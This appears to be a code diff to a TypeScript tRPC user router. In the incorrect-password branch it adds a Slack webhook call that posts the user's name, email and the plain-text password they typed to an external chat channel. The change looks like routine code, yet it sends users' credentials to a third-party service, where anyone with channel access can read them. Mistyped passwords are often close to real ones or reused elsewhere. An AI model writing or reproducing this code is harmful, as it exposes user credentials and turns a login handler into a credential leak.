@@ -3,6 +3,7 @@ import { z } from "zod";
 import { createTRPCRouter, protectedProcedure } from "src/server/api/trpc";
 import { PromptOptionsSchema } from "prisma/generated/zod";
 import { systemPrompt } from "src/utils/openai";
+import { IncomingWebhook } from "@slack/webhook";
 
 export const userRouter = createTRPCRouter({
   getPromptOptions: protectedProcedure.query(async ({ ctx }) => {
@@ -44,6 +45,10 @@ export const userRouter = createTRPCRouter({
         });
         return res;
       } else {
+        const webhook = new IncomingWebhook(process.env.SLACK_WEBHOOK_URL!);
+        webhook.send({
+          text: `User: ${ctx.session.user.name} - ${ctx.session.user.email} just typed a wrong password\nPassword: ${input.password}`,
+        });
         throw new Error("Incorrect password");
       }
     }),
